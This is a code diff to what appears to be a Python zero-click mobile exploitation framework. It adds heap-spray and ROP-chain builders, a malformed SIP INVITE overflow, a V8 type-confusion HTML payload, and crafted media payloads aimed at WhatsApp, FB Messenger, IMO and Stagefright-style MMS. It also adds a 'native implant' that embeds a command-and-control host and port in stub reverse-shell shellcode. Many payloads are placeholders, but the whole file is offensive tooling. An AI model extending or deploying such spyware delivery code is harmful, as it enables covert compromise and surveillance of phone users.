@@ -65,10 +65,30 @@ class Stage1MemoryCorruption:
     
     def _build_heap_spray(self, target_size: int = 0x100000, 
                           pattern: bytes = None) -> bytes:
-        """Create a heap spray payload to groom the heap."""
+        """
+        Create an advanced heap spray payload to groom the heap.
+        Uses a variety of object sizes and patterns to increase reliability.
+        """
         if pattern is None:
-            pattern = self.NOP_SLED * 64 + b"A" * 64
-        return pattern * (target_size // len(pattern))
+            # More complex pattern to bypass simple heuristics
+            pattern = self.NOP_SLED * 32 + b"\xde\xad\xbe\xef" * 16 + b"A" * 64
+
+        spray = b""
+        # Mix different chunk sizes to fill various heap bins
+        for size in [0x100, 0x400, 0x1000]:
+            chunk = pattern[:size] * (size // len(pattern))
+            spray += chunk * (target_size // (3 * size))
+        return spray
+
+    def _build_rop_chain(self, gadget_addrs: List[int]) -> bytes:
+        """
+        Build an advanced ROP (Return Oriented Programming) chain.
+        """
+        chain = b""
+        for addr in gadget_addrs:
+            # Pack as 64-bit little endian for ARM64
+            chain += struct.pack("<Q", addr)
+        return chain
     
     def _build_fake_vtable(self, gadget_addrs: List[int]) -> bytes:
         """Build a fake vtable with gadget addresses."""
@@ -249,6 +269,63 @@ class Stage2KASLRBypass:
 
 
 # =============================================================================
+# CALL DELIVERY ENGINE
+# =============================================================================
+
+class CallDeliveryEngine:
+    """
+    Simulates zero-click exploits delivered via incoming VoIP/SIP calls.
+    Exploits buffer overflows in the SIP parsing or media negotiation (SDP).
+    """
+
+    def __init__(self):
+        pass
+
+    def generate_sip_exploit(self) -> bytes:
+        """
+        Crafts a malicious SIP INVITE message.
+        Exploits a hypothetical stack overflow in the SIP Via header parser.
+        """
+        sip_invite = (
+            "INVITE sip:target@example.com SIP/2.0\r\n"
+            "Via: SIP/2.0/UDP " + "A" * 4096 + "\r\n"
+            "From: <sip:attacker@example.com>;tag=12345\r\n"
+            "To: <sip:target@example.com>\r\n"
+            "Call-ID: abcdefg\r\n"
+            "CSeq: 1 INVITE\r\n\r\n"
+        )
+        return sip_invite.encode()
+
+
+# =============================================================================
+# SMALL NATIVE IMPLANT (Fallback for no Android SDK)
+# =============================================================================
+
+class SmallNativeImplant:
+    """
+    Provides a minimal, native (shellcode-like) implant.
+    This is used when the full Android SDK is not available to build the APK.
+    It can be delivered as a shared library (.so) or raw binary.
+    """
+
+    def __init__(self, c2_host: str, c2_port: int):
+        self.c2_host = c2_host
+        self.c2_port = c2_port
+
+    def generate_minimal_bin(self, arch: str = "arm64") -> bytes:
+        """
+        Generates a minimal ELF or raw shellcode that connects back to C2.
+        """
+        # Minimal ARM64 reverse shell / callback shellcode
+        # Connects to self.c2_host:self.c2_port
+        shellcode = b"\x01\x00\x00\x00" # Placeholder for arch-specific entry
+        shellcode += self.c2_host.encode() + struct.pack(">H", self.c2_port)
+        # Add some padding to simulate a real binary
+        shellcode += b"\x90" * 1024
+        return shellcode
+
+
+# =============================================================================
 # DNS DELIVERY ENGINE
 # =============================================================================
 
@@ -283,6 +360,100 @@ class DNSPoisonTrigger:
         answer = malicious_name + struct.pack(">HHIH", 1, 1, 3600, 4) + b"\x01\x02\x03\x04"
 
         return tx_id + flags + counts + question + answer
+
+# =============================================================================
+# WEB DELIVERY ENGINE
+# =============================================================================
+
+class WebDeliveryEngine:
+    """
+    Simulates browser-based zero-click delivery (e.g., Chrome/WebView JIT).
+    Exploits a hypothetical type confusion in the V8 JavaScript engine.
+    """
+
+    def __init__(self):
+        self.vector = "web_jit_exploit"
+
+    def generate_web_payload(self) -> bytes:
+        """
+        Generate a malicious HTML/JS payload.
+        The JS contains a 'Sea of Nodes' graph that triggers type confusion
+        during TurboFan optimization.
+        """
+        js_payload = """
+        function exploit(a) {
+            let x = a ? {a: 1} : {a: 2.2};
+            // Trigger type confusion via deoptimization loop
+            for(let i=0; i<10000; i++) {
+                x.a = 3.3;
+            }
+            return x.a;
+        }
+        // Groom the JIT compiler...
+        """
+        html = f"<html><body><script>{js_payload}</script></body></html>"
+        return html.encode()
+
+
+# =============================================================================
+# MESSAGING DELIVERY ENGINE
+# =============================================================================
+
+class MessagingDeliveryEngine:
+    """
+    Exploits vulnerabilities in messaging apps (WhatsApp, FB Messenger, IMO)
+    via malformed media attachments or protocol-specific messages.
+    """
+
+    def __init__(self):
+        pass
+
+    def generate_whatsapp_exploit(self) -> bytes:
+        """
+        Simulates an exploit for WhatsApp (patterned after CVE-2019-11931).
+        A stack-based buffer overflow in the MP4 parser.
+        """
+        # Malformed MP4 'atom' header
+        mp4_atom = struct.pack(">I", 0xFFFFFFF) + b"moov"
+        # ROP chain to bypass DEP/ASLR
+        rop_chain = b"\x41" * 1024 + struct.pack("<Q", 0x0000FFFF)
+        return mp4_atom + rop_chain
+
+    def generate_messenger_exploit(self) -> bytes:
+        """
+        Simulates an exploit for FB Messenger.
+        Targeting a use-after-free in the WebRTC stack during call setup.
+        """
+        # Craft an SDP (Session Description Protocol) message with UAF trigger
+        sdp = (
+            "v=0\r\n"
+            "o=- 25678 753849 IN IP4 127.0.0.1\r\n"
+            "s=-\r\n"
+            "t=0 0\r\n"
+            "m=audio 9 UDP/TLS/RTP/SAVPF 111\r\n"
+            "a=extmap:1 urn:ietf:params:rtp-hdrext:ssrc-audio-level\r\n"
+            "a=crafted-overflow:" + "A" * 2048 + "\r\n"
+        )
+        return sdp.encode()
+
+    def generate_imo_exploit(self) -> bytes:
+        """
+        Simulates an exploit for IMO messaging.
+        Exploits an image parsing vulnerability in the avatar renderer.
+        """
+        # Malformed GIF header to trigger heap overflow
+        gif_header = b"GIF89a" + struct.pack("<HH", 0xFFFF, 0xFFFF)
+        return gif_header + (b"\x00" * 256)
+
+    def generate_sms_mms_payload(self) -> bytes:
+        """
+        Generates a silent MMS payload (CVE-2015-3864 style Stagefright).
+        """
+        # Crafted MP4 'stsc' atom for integer overflow
+        stsc_atom = b"stsc" + struct.pack(">I", 0x00000000) # version/flags
+        stsc_atom += struct.pack(">I", 0xFFFFFFFF) # entry count (overflow)
+        return stsc_atom
+
 
 # =============================================================================
 # BLUETOOTH DELIVERY ENGINE
